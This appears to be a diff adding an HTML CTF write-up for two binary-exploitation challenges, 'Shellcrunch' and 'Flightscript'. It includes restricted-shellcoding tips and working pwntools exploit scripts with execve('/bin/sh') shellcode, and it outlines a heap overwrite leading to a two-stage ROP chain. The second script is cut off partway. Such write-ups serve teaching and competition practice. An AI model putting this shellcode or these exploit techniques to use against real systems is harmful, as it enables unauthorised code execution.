@@ -1,0 +1,332 @@
+<h2 id="shellcrunch">Shellcrunch</h2>
+<p>This is a restricted shellcoding problem with two main steps. The
+first is that we have to pass a blacklist of bytes.</p>
+<h3 id="shellcode-restrictions">Shellcode Restrictions</h3>
+<p>We cannot have any 0x3b, 0x2f, 0x62, 0x69, 0x6e, 0x73, 0x68, or 0x0.
+This means that we can’t use execve syscall (0x3b), we can’t encode any
+pointers (0x0), and we can’t write <q>flag</q> or <q>/</q>.</p>
+<p>Then our shellcode will be passed through an auto xor key cipher.
+Where the current byte will be xored with the next byte.</p>
+<p>Then finally, 0xf4f4f4f4 (hlt instruction) will replace our payload
+once in a while.</p>
+<p>The first challenge would be getting past the auto xor key cipher. We
+can write a quick function to make sure our shellcode is passing through
+the xor cipher properly.</p>
+<pre><code>def mangle_shellcode(shellcode):
+    shellcode = bytearray(shellcode)
+    shell_len = len(shellcode)
+    index = (shell_len - 2) // 4 * 4  
+
+    # Reverse the mangle operation by XORing backwards
+    while index &gt;= 0:
+        shellcode[index] ^= shellcode[index + 1]
+        index -= 4
+
+    log.info(f&quot;Mangled shellcode {shellcode}&quot;)
+    blacklist = [b&quot;\x68&quot;, b&quot;\x6e&quot;, b&quot;\x73&quot;, b&quot;\x2f&quot;, b&quot;\x69&quot;, b&quot;\x62&quot;, b&quot;\x3b&quot;, b&quot;\x00&quot;] 
+
+    for b in shellcode: 
+        if b in blacklist:
+            log.info(f&quot;Invalid shellcode for {b}&quot;)
+            return bytes(0)
+ 
+    return bytes(shellcode)</code></pre>
+<h3 id="getting-over-hlt">Getting over hlt</h3>
+<p>Once that occurs, then we have another problem. Our shellcode that
+has been replaced with 0xf4 will halt execution and stop our shellcode
+from continuing to execute. To get pass this I used a relative jump
+instruction (jmp 4 0xeb04) to jump over the hlt instructions.</p>
+<p>From there, I can do a few bytes for instructions that I need to
+execute, and then a jmp 4 to skip over the hlt instructions. My goal
+when calling this shellcode is to call a read to read in unrestricted
+shellcode.</p>
+<h3 id="restricted-shellcoding-tips">Restricted Shellcoding Tips</h3>
+<blockquote>
+<p>Generally in any type of restricted shellcoding problem like this, it
+is the quickest to call read to read in more shellcode instead of
+continuing to craft shellcode in the restricted environment. In these
+types of problems there are a few things that are almost always
+guarenteed.</p>
+<p>Another tip is to use any values in registers that are leftover when
+executing your shellcode, ie pointers, and other values that you can use
+later.</p>
+</blockquote>
+<ol type="1">
+<li>The shellcode buffer will be stored in at least one of our registers
+when executing the shellcode.</li>
+</ol>
+<ol type="a">
+<li>This is because in order to jump to the address of the shellcode we
+need to put it into a register and then execute a jmp reg
+instruction.</li>
+</ol>
+<ol start="3" type="1">
+<li>the read syscall will be in the binary. (How else can you read in
+shellcode in the first place, and any data).</li>
+<li>the state of the registers will be more consistent, unless the
+registers are cleared before jumping to the shellcode.</li>
+</ol>
+<p>With making a read syscall to read in more shellcode our goal. We
+only have to do 4 things:</p>
+<ul>
+<li>Set rax = 0</li>
+<li>Set rdi = 0</li>
+<li>Set rsi to our shellcode buffer</li>
+<li>Set rdx = some big enough number (can be anything)</li>
+</ul>
+<p>In our current state, the only thing we have is that rdx is our
+shellcode buffer. So we can use these gadgets: * xchg rdx, rsi gadget to
+set rsi * xchg rdx, reg to set the value to a reasonable number * xor
+rdi, rdi to set it to 0</p>
+<p>Filling these requirements can usually be easier than trying to call
+execve(<q>/bin/sh</q>,0,0,0) because we would have to get <q>/bin/sh</q>
+into writeable memory, and set rax = 0x3b. These can be more difficult
+in a restricted shellcoding environments. Whereas with the read call,
+all we need to do is xchg and set registers to 0.</p>
+<div class="sourceCode" id="cb2"><pre
+class="sourceCode python"><code class="sourceCode python"><span id="cb2-1"><a href="#cb2-1" aria-hidden="true" tabindex="-1"></a><span class="co">#! /usr/bin/python</span></span>
+<span id="cb2-2"><a href="#cb2-2" aria-hidden="true" tabindex="-1"></a><span class="im">from</span> pwn <span class="im">import</span> <span class="op">*</span></span>
+<span id="cb2-3"><a href="#cb2-3" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-4"><a href="#cb2-4" aria-hidden="true" tabindex="-1"></a>context.update(</span>
+<span id="cb2-5"><a href="#cb2-5" aria-hidden="true" tabindex="-1"></a>        arch<span class="op">=</span><span class="st">&quot;amd64&quot;</span>,</span>
+<span id="cb2-6"><a href="#cb2-6" aria-hidden="true" tabindex="-1"></a>        endian<span class="op">=</span><span class="st">&quot;little&quot;</span>,</span>
+<span id="cb2-7"><a href="#cb2-7" aria-hidden="true" tabindex="-1"></a>        <span class="co">#log_level=&quot;debug&quot;,</span></span>
+<span id="cb2-8"><a href="#cb2-8" aria-hidden="true" tabindex="-1"></a>        log_level<span class="op">=</span><span class="st">&quot;info&quot;</span>,</span>
+<span id="cb2-9"><a href="#cb2-9" aria-hidden="true" tabindex="-1"></a>        os<span class="op">=</span><span class="st">&quot;linux&quot;</span>,</span>
+<span id="cb2-10"><a href="#cb2-10" aria-hidden="true" tabindex="-1"></a>        terminal<span class="op">=</span>[<span class="st">&quot;alacritty&quot;</span>, <span class="st">&quot;-e&quot;</span>]</span>
+<span id="cb2-11"><a href="#cb2-11" aria-hidden="true" tabindex="-1"></a>)</span>
+<span id="cb2-12"><a href="#cb2-12" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-13"><a href="#cb2-13" aria-hidden="true" tabindex="-1"></a>to <span class="op">=</span> <span class="dv">2</span></span>
+<span id="cb2-14"><a href="#cb2-14" aria-hidden="true" tabindex="-1"></a>ru <span class="op">=</span> <span class="kw">lambda</span> p,s: p.recvuntil(s, timeout<span class="op">=</span>to)</span>
+<span id="cb2-15"><a href="#cb2-15" aria-hidden="true" tabindex="-1"></a>rl <span class="op">=</span> <span class="kw">lambda</span> p: p.recvline()</span>
+<span id="cb2-16"><a href="#cb2-16" aria-hidden="true" tabindex="-1"></a>sla <span class="op">=</span> <span class="kw">lambda</span> p,a,b: p.sendlineafter(a, b, timeout<span class="op">=</span>to)</span>
+<span id="cb2-17"><a href="#cb2-17" aria-hidden="true" tabindex="-1"></a>sl <span class="op">=</span> <span class="kw">lambda</span> p,a: p.sendline(a)</span>
+<span id="cb2-18"><a href="#cb2-18" aria-hidden="true" tabindex="-1"></a>up <span class="op">=</span> <span class="kw">lambda</span> b: <span class="bu">int</span>.from_bytes(b, byteorder<span class="op">=</span><span class="st">&quot;little&quot;</span>)</span>
+<span id="cb2-19"><a href="#cb2-19" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-20"><a href="#cb2-20" aria-hidden="true" tabindex="-1"></a>SERVICE <span class="op">=</span> <span class="st">&quot;chal.competitivecyber.club&quot;</span></span>
+<span id="cb2-21"><a href="#cb2-21" aria-hidden="true" tabindex="-1"></a>PORT <span class="op">=</span> <span class="dv">3004</span></span>
+<span id="cb2-22"><a href="#cb2-22" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-23"><a href="#cb2-23" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> start(binary):</span>
+<span id="cb2-24"><a href="#cb2-24" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-25"><a href="#cb2-25" aria-hidden="true" tabindex="-1"></a>    gs <span class="op">=</span> <span class="st">&#39;&#39;&#39;</span></span>
+<span id="cb2-26"><a href="#cb2-26" aria-hidden="true" tabindex="-1"></a><span class="st">        set context-sections stack regs disasm</span></span>
+<span id="cb2-27"><a href="#cb2-27" aria-hidden="true" tabindex="-1"></a><span class="st">        set show-compact-regs on</span></span>
+<span id="cb2-28"><a href="#cb2-28" aria-hidden="true" tabindex="-1"></a><span class="st">        set resolve-heap-via-heuristic on</span></span>
+<span id="cb2-29"><a href="#cb2-29" aria-hidden="true" tabindex="-1"></a><span class="st">        set follow-fork-mode parent</span></span>
+<span id="cb2-30"><a href="#cb2-30" aria-hidden="true" tabindex="-1"></a><span class="st">    &#39;&#39;&#39;</span></span>
+<span id="cb2-31"><a href="#cb2-31" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-32"><a href="#cb2-32" aria-hidden="true" tabindex="-1"></a>    <span class="cf">if</span> args.GDB:</span>
+<span id="cb2-33"><a href="#cb2-33" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> gdb.debug(binary, gdbscript<span class="op">=</span>gs)</span>
+<span id="cb2-34"><a href="#cb2-34" aria-hidden="true" tabindex="-1"></a>    <span class="cf">elif</span> args.REMOTE:</span>
+<span id="cb2-35"><a href="#cb2-35" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> remote(SERVICE,PORT)</span>
+<span id="cb2-36"><a href="#cb2-36" aria-hidden="true" tabindex="-1"></a>    <span class="cf">else</span>:</span>
+<span id="cb2-37"><a href="#cb2-37" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> process(binary)</span>
+<span id="cb2-38"><a href="#cb2-38" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-39"><a href="#cb2-39" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-40"><a href="#cb2-40" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> mangle_shellcode(shellcode):</span>
+<span id="cb2-41"><a href="#cb2-41" aria-hidden="true" tabindex="-1"></a>    shellcode <span class="op">=</span> <span class="bu">bytearray</span>(shellcode)</span>
+<span id="cb2-42"><a href="#cb2-42" aria-hidden="true" tabindex="-1"></a>    shell_len <span class="op">=</span> <span class="bu">len</span>(shellcode)</span>
+<span id="cb2-43"><a href="#cb2-43" aria-hidden="true" tabindex="-1"></a>    index <span class="op">=</span> (shell_len <span class="op">-</span> <span class="dv">2</span>) <span class="op">//</span> <span class="dv">4</span> <span class="op">*</span> <span class="dv">4</span>  </span>
+<span id="cb2-44"><a href="#cb2-44" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-45"><a href="#cb2-45" aria-hidden="true" tabindex="-1"></a>    <span class="co"># Reverse the mangle operation by XORing backwards</span></span>
+<span id="cb2-46"><a href="#cb2-46" aria-hidden="true" tabindex="-1"></a>    <span class="cf">while</span> index <span class="op">&gt;=</span> <span class="dv">0</span>:</span>
+<span id="cb2-47"><a href="#cb2-47" aria-hidden="true" tabindex="-1"></a>        shellcode[index] <span class="op">^=</span> shellcode[index <span class="op">+</span> <span class="dv">1</span>]</span>
+<span id="cb2-48"><a href="#cb2-48" aria-hidden="true" tabindex="-1"></a>        index <span class="op">-=</span> <span class="dv">4</span></span>
+<span id="cb2-49"><a href="#cb2-49" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-50"><a href="#cb2-50" aria-hidden="true" tabindex="-1"></a>    log.info(<span class="ss">f&quot;Mangled shellcode </span><span class="sc">{</span>shellcode<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-51"><a href="#cb2-51" aria-hidden="true" tabindex="-1"></a>    blacklist <span class="op">=</span> [<span class="st">b&quot;</span><span class="ch">\x68</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x6e</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x73</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x2f</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x69</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x62</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x3b</span><span class="st">&quot;</span>, <span class="st">b&quot;</span><span class="ch">\x00</span><span class="st">&quot;</span>] </span>
+<span id="cb2-52"><a href="#cb2-52" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-53"><a href="#cb2-53" aria-hidden="true" tabindex="-1"></a>    <span class="cf">for</span> b <span class="kw">in</span> shellcode: </span>
+<span id="cb2-54"><a href="#cb2-54" aria-hidden="true" tabindex="-1"></a>        <span class="cf">if</span> b <span class="kw">in</span> blacklist:</span>
+<span id="cb2-55"><a href="#cb2-55" aria-hidden="true" tabindex="-1"></a>            log.info(<span class="ss">f&quot;Invalid shellcode for </span><span class="sc">{</span>b<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-56"><a href="#cb2-56" aria-hidden="true" tabindex="-1"></a>            <span class="cf">return</span> <span class="bu">bytes</span>(<span class="dv">0</span>)</span>
+<span id="cb2-57"><a href="#cb2-57" aria-hidden="true" tabindex="-1"></a> </span>
+<span id="cb2-58"><a href="#cb2-58" aria-hidden="true" tabindex="-1"></a>    <span class="cf">return</span> <span class="bu">bytes</span>(shellcode)</span>
+<span id="cb2-59"><a href="#cb2-59" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-60"><a href="#cb2-60" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-61"><a href="#cb2-61" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> exploit(p,e):</span>
+<span id="cb2-62"><a href="#cb2-62" aria-hidden="true" tabindex="-1"></a>    <span class="co"># Relative jmp 4 to jmp over four hlt instructions</span></span>
+<span id="cb2-63"><a href="#cb2-63" aria-hidden="true" tabindex="-1"></a>    jmp_4 <span class="op">=</span> <span class="st">b&quot;</span><span class="ch">\xeb\x04</span><span class="st">&quot;</span></span>
+<span id="cb2-64"><a href="#cb2-64" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb2-65"><a href="#cb2-65" aria-hidden="true" tabindex="-1"></a>    <span class="co"># Some random filler that will be replaced with 0xf4f4f4f4</span></span>
+<span id="cb2-66"><a href="#cb2-66" aria-hidden="true" tabindex="-1"></a>    filler <span class="op">=</span> <span class="st">b&quot;</span><span class="ch">\xf4\x90\xf4\x90</span><span class="st">&quot;</span></span>
+<span id="cb2-67"><a href="#cb2-67" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-68"><a href="#cb2-68" aria-hidden="true" tabindex="-1"></a>    <span class="co"># Call read(0, &amp;buf, 0x200)</span></span>
+<span id="cb2-69"><a href="#cb2-69" aria-hidden="true" tabindex="-1"></a>    shellcode <span class="op">=</span>  jmp_4 <span class="op">+</span> filler <span class="op">+</span> asm(<span class="st">&quot;xchg rdx, rsi&quot;</span>) <span class="op">+</span> asm(<span class="st">&quot;xor rdi,rdi&quot;</span>)</span>
+<span id="cb2-70"><a href="#cb2-70" aria-hidden="true" tabindex="-1"></a>    shellcode <span class="op">+=</span> jmp_4 <span class="op">+</span> filler <span class="op">+</span> asm(<span class="st">&quot;add rsi, 0x20&quot;</span>) <span class="op">+</span> asm(<span class="st">&quot;nop&quot;</span>) <span class="op">+</span> asm(<span class="st">&quot;nop&quot;</span>)</span>
+<span id="cb2-71"><a href="#cb2-71" aria-hidden="true" tabindex="-1"></a>    shellcode <span class="op">+=</span> jmp_4 <span class="op">+</span> filler <span class="op">+</span> asm(<span class="st">&quot;xchg r11, rdx&quot;</span>) <span class="op">+</span> asm(<span class="st">&quot;syscall&quot;</span>)    </span>
+<span id="cb2-72"><a href="#cb2-72" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-73"><a href="#cb2-73" aria-hidden="true" tabindex="-1"></a>    <span class="co"># execve(&quot;/bin/sh&quot;, 0, 0)</span></span>
+<span id="cb2-74"><a href="#cb2-74" aria-hidden="true" tabindex="-1"></a>    easy_shellcode <span class="op">=</span> asm(<span class="st">&quot;&quot;&quot;</span></span>
+<span id="cb2-75"><a href="#cb2-75" aria-hidden="true" tabindex="-1"></a><span class="st">        movabs r15, 0x68732f6e69622f </span></span>
+<span id="cb2-76"><a href="#cb2-76" aria-hidden="true" tabindex="-1"></a><span class="st">        push r15</span></span>
+<span id="cb2-77"><a href="#cb2-77" aria-hidden="true" tabindex="-1"></a><span class="st">        mov rdi, rsp</span></span>
+<span id="cb2-78"><a href="#cb2-78" aria-hidden="true" tabindex="-1"></a><span class="st">        xor rsi, rsi</span></span>
+<span id="cb2-79"><a href="#cb2-79" aria-hidden="true" tabindex="-1"></a><span class="st">        xor rdx, rdx</span></span>
+<span id="cb2-80"><a href="#cb2-80" aria-hidden="true" tabindex="-1"></a><span class="st">        mov eax, 0x3b</span></span>
+<span id="cb2-81"><a href="#cb2-81" aria-hidden="true" tabindex="-1"></a><span class="st">        syscall</span></span>
+<span id="cb2-82"><a href="#cb2-82" aria-hidden="true" tabindex="-1"></a><span class="st">    &quot;&quot;&quot;</span>)</span>
+<span id="cb2-83"><a href="#cb2-83" aria-hidden="true" tabindex="-1"></a>         </span>
+<span id="cb2-84"><a href="#cb2-84" aria-hidden="true" tabindex="-1"></a>    mangled_shellcode <span class="op">=</span> mangle_shellcode(shellcode)</span>
+<span id="cb2-85"><a href="#cb2-85" aria-hidden="true" tabindex="-1"></a>     </span>
+<span id="cb2-86"><a href="#cb2-86" aria-hidden="true" tabindex="-1"></a>    log.info(<span class="ss">f&quot;Shellcode </span><span class="sc">{</span>shellcode<span class="sc">}</span><span class="ss"> </span><span class="sc">{</span><span class="bu">len</span>(shellcode)<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-87"><a href="#cb2-87" aria-hidden="true" tabindex="-1"></a>    log.info(<span class="ss">f&quot;Mangled shellcode </span><span class="sc">{</span>mangled_shellcode<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-88"><a href="#cb2-88" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-89"><a href="#cb2-89" aria-hidden="true" tabindex="-1"></a>    sl(p,mangled_shellcode)</span>
+<span id="cb2-90"><a href="#cb2-90" aria-hidden="true" tabindex="-1"></a>    <span class="co">#sl(p,shellcode)</span></span>
+<span id="cb2-91"><a href="#cb2-91" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb2-92"><a href="#cb2-92" aria-hidden="true" tabindex="-1"></a>    pause()</span>
+<span id="cb2-93"><a href="#cb2-93" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-94"><a href="#cb2-94" aria-hidden="true" tabindex="-1"></a>    sl(p, <span class="st">b&quot;</span><span class="ch">\x90</span><span class="st">&quot;</span><span class="op">*</span><span class="bn">0x30</span> <span class="op">+</span> easy_shellcode)</span>
+<span id="cb2-95"><a href="#cb2-95" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-96"><a href="#cb2-96" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-97"><a href="#cb2-97" aria-hidden="true" tabindex="-1"></a>    p.interactive()</span>
+<span id="cb2-98"><a href="#cb2-98" aria-hidden="true" tabindex="-1"></a>    </span>
+<span id="cb2-99"><a href="#cb2-99" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-100"><a href="#cb2-100" aria-hidden="true" tabindex="-1"></a><span class="cf">if</span> <span class="va">__name__</span><span class="op">==</span><span class="st">&quot;__main__&quot;</span>:</span>
+<span id="cb2-101"><a href="#cb2-101" aria-hidden="true" tabindex="-1"></a>    <span class="bu">file</span> <span class="op">=</span> args.BIN</span>
+<span id="cb2-102"><a href="#cb2-102" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-103"><a href="#cb2-103" aria-hidden="true" tabindex="-1"></a>    p <span class="op">=</span> start(<span class="bu">file</span>)</span>
+<span id="cb2-104"><a href="#cb2-104" aria-hidden="true" tabindex="-1"></a>    e <span class="op">=</span> context.binary <span class="op">=</span> ELF(<span class="bu">file</span>)</span>
+<span id="cb2-105"><a href="#cb2-105" aria-hidden="true" tabindex="-1"></a>    <span class="co">#l = ELF(&quot;./libc.so.6&quot;)</span></span>
+<span id="cb2-106"><a href="#cb2-106" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-107"><a href="#cb2-107" aria-hidden="true" tabindex="-1"></a>    exploit(p,e)</span></code></pre></div>
+<h2 id="flightscript">Flightscript</h2>
+<p>This is a simple heap note challenge on libc 2.35 with full green
+mitigations. However, in main, there is a read with a global variable as
+the size for the read. Since the size is writable, that will be our
+target to overwrite with a big enough number.</p>
+<p>We’re given the standard create, edit, and delete. However, we don’t
+have a view so we probably won’t be able to get a leak very easily.</p>
+<p>In the edit tag function, we can edit a value + 0x18 offset from the
+chunk. We can use this as our first overwrite primitive.</p>
+<p>Our target goal is to overwrite log_len which will be the size used
+in the create log file function.</p>
+<p>Then we can use a two stage rop chain to first leak libc, and then do
+system(<q>/bin/sh</q>) on the second chain.</p>
+<div class="sourceCode" id="cb3"><pre
+class="sourceCode python"><code class="sourceCode python"><span id="cb3-1"><a href="#cb3-1" aria-hidden="true" tabindex="-1"></a><span class="co">#! /usr/bin/python</span></span>
+<span id="cb3-2"><a href="#cb3-2" aria-hidden="true" tabindex="-1"></a><span class="im">from</span> pwn <span class="im">import</span> <span class="op">*</span></span>
+<span id="cb3-3"><a href="#cb3-3" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-4"><a href="#cb3-4" aria-hidden="true" tabindex="-1"></a>context.update(</span>
+<span id="cb3-5"><a href="#cb3-5" aria-hidden="true" tabindex="-1"></a>        arch<span class="op">=</span><span class="st">&quot;amd64&quot;</span>,</span>
+<span id="cb3-6"><a href="#cb3-6" aria-hidden="true" tabindex="-1"></a>        endian<span class="op">=</span><span class="st">&quot;little&quot;</span>,</span>
+<span id="cb3-7"><a href="#cb3-7" aria-hidden="true" tabindex="-1"></a>        log_level<span class="op">=</span><span class="st">&quot;debug&quot;</span>,</span>
+<span id="cb3-8"><a href="#cb3-8" aria-hidden="true" tabindex="-1"></a>        os<span class="op">=</span><span class="st">&quot;linux&quot;</span>,</span>
+<span id="cb3-9"><a href="#cb3-9" aria-hidden="true" tabindex="-1"></a>        terminal<span class="op">=</span>[<span class="st">&quot;alacritty&quot;</span>, <span class="st">&quot;-e&quot;</span>]</span>
+<span id="cb3-10"><a href="#cb3-10" aria-hidden="true" tabindex="-1"></a>)</span>
+<span id="cb3-11"><a href="#cb3-11" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-12"><a href="#cb3-12" aria-hidden="true" tabindex="-1"></a>to <span class="op">=</span> <span class="dv">2</span></span>
+<span id="cb3-13"><a href="#cb3-13" aria-hidden="true" tabindex="-1"></a>ru <span class="op">=</span> <span class="kw">lambda</span> p,s: p.recvuntil(s, timeout<span class="op">=</span>to)</span>
+<span id="cb3-14"><a href="#cb3-14" aria-hidden="true" tabindex="-1"></a>rl <span class="op">=</span> <span class="kw">lambda</span> p: p.recvline()</span>
+<span id="cb3-15"><a href="#cb3-15" aria-hidden="true" tabindex="-1"></a>sla <span class="op">=</span> <span class="kw">lambda</span> p,a,b: p.sendlineafter(a, b, timeout<span class="op">=</span>to)</span>
+<span id="cb3-16"><a href="#cb3-16" aria-hidden="true" tabindex="-1"></a>sl <span class="op">=</span> <span class="kw">lambda</span> p,a: p.sendline(a)</span>
+<span id="cb3-17"><a href="#cb3-17" aria-hidden="true" tabindex="-1"></a>up <span class="op">=</span> <span class="kw">lambda</span> b: <span class="bu">int</span>.from_bytes(b, byteorder<span class="op">=</span><span class="st">&quot;little&quot;</span>)</span>
+<span id="cb3-18"><a href="#cb3-18" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-19"><a href="#cb3-19" aria-hidden="true" tabindex="-1"></a>SERVICE <span class="op">=</span> <span class="st">&quot;chal.competitivecyber.club&quot;</span></span>
+<span id="cb3-20"><a href="#cb3-20" aria-hidden="true" tabindex="-1"></a>PORT <span class="op">=</span> <span class="dv">8885</span></span>
+<span id="cb3-21"><a href="#cb3-21" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-22"><a href="#cb3-22" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> start(binary):</span>
+<span id="cb3-23"><a href="#cb3-23" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-24"><a href="#cb3-24" aria-hidden="true" tabindex="-1"></a>    gs <span class="op">=</span> <span class="st">&#39;&#39;&#39;</span></span>
+<span id="cb3-25"><a href="#cb3-25" aria-hidden="true" tabindex="-1"></a><span class="st">        set context-sections stack regs disasm</span></span>
+<span id="cb3-26"><a href="#cb3-26" aria-hidden="true" tabindex="-1"></a><span class="st">        set show-compact-regs on</span></span>
+<span id="cb3-27"><a href="#cb3-27" aria-hidden="true" tabindex="-1"></a><span class="st">        set resolve-heap-via-heuristic on</span></span>
+<span id="cb3-28"><a href="#cb3-28" aria-hidden="true" tabindex="-1"></a><span class="st">        set follow-fork-mode parent</span></span>
+<span id="cb3-29"><a href="#cb3-29" aria-hidden="true" tabindex="-1"></a><span class="st">    &#39;&#39;&#39;</span></span>
+<span id="cb3-30"><a href="#cb3-30" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-31"><a href="#cb3-31" aria-hidden="true" tabindex="-1"></a>    <span class="cf">if</span> args.GDB:</span>
+<span id="cb3-32"><a href="#cb3-32" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> gdb.debug(binary, gdbscript<span class="op">=</span>gs)</span>
+<span id="cb3-33"><a href="#cb3-33" aria-hidden="true" tabindex="-1"></a>    <span class="cf">elif</span> args.REMOTE:</span>
+<span id="cb3-34"><a href="#cb3-34" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> remote(SERVICE,PORT)</span>
+<span id="cb3-35"><a href="#cb3-35" aria-hidden="true" tabindex="-1"></a>    <span class="cf">else</span>:</span>
+<span id="cb3-36"><a href="#cb3-36" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> process(binary)</span>
+<span id="cb3-37"><a href="#cb3-37" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-38"><a href="#cb3-38" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> create(p,size,value,yesorno):</span>
+<span id="cb3-39"><a href="#cb3-39" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;&gt;&gt;&quot;</span>)</span>
+<span id="cb3-40"><a href="#cb3-40" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="st">b&quot;2&quot;</span>)</span>
+<span id="cb3-41"><a href="#cb3-41" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;flightlog &gt;&gt; &quot;</span>)</span>
+<span id="cb3-42"><a href="#cb3-42" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="st">b&quot;%i&quot;</span> <span class="op">%</span> size)</span>
+<span id="cb3-43"><a href="#cb3-43" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;flightscript &gt;&gt; &quot;</span>)</span>
+<span id="cb3-44"><a href="#cb3-44" aria-hidden="true" tabindex="-1"></a>    sl(p,value)</span>
+<span id="cb3-45"><a href="#cb3-45" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;(y/n) &gt;&gt;&quot;</span>)</span>
+<span id="cb3-46"><a href="#cb3-46" aria-hidden="true" tabindex="-1"></a>    sl(p,yesorno)</span>
+<span id="cb3-47"><a href="#cb3-47" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-48"><a href="#cb3-48" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> edit(p,index,value):</span>
+<span id="cb3-49"><a href="#cb3-49" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;&gt;&gt;&quot;</span>)</span>
+<span id="cb3-50"><a href="#cb3-50" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="st">b&quot;3&quot;</span>)</span>
+<span id="cb3-51"><a href="#cb3-51" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;index &gt;&gt;&quot;</span>)</span>
+<span id="cb3-52"><a href="#cb3-52" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="st">&quot;</span><span class="sc">%i</span><span class="st">&quot;</span> <span class="op">%</span> index)</span>
+<span id="cb3-53"><a href="#cb3-53" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;(8) &gt;&gt;&quot;</span>)</span>
+<span id="cb3-54"><a href="#cb3-54" aria-hidden="true" tabindex="-1"></a>    sl(p,value)</span>
+<span id="cb3-55"><a href="#cb3-55" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-56"><a href="#cb3-56" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> delete(p, index):</span>
+<span id="cb3-57"><a href="#cb3-57" aria-hidden="true" tabindex="-1"></a>    ru(p, <span class="st">b&quot;&gt;&gt;&quot;</span>)</span>
+<span id="cb3-58"><a href="#cb3-58" aria-hidden="true" tabindex="-1"></a>    sl(p, <span class="st">b&quot;4&quot;</span>)</span>
+<span id="cb3-59"><a href="#cb3-59" aria-hidden="true" tabindex="-1"></a>    ru(p, <span class="st">b&quot;index &gt;&gt;&quot;</span>)</span>
+<span id="cb3-60"><a href="#cb3-60" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="st">&quot;</span><span class="sc">%i</span><span class="st">&quot;</span> <span class="op">%</span> index)</span>
+<span id="cb3-61"><a href="#cb3-61" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-62"><a href="#cb3-62" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> exit_prog(p):</span>
+<span id="cb3-63"><a href="#cb3-63" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;&gt;&gt;&quot;</span>)</span>
+<span id="cb3-64"><a href="#cb3-64" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="st">b&quot;5&quot;</span>)</span>
+<span id="cb3-65"><a href="#cb3-65" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb3-66"><a href="#cb3-66" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> create_flightlog(p,value):</span>
+<span id="cb3-67"><a href="#cb3-67" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;&gt;&gt;&quot;</span>)</span>
+<span id="cb3-68"><a href="#cb3-68" aria-hidden="true" tabindex="-1"></a>    sl(p, <span class="st">b&quot;1&quot;</span>)</span>
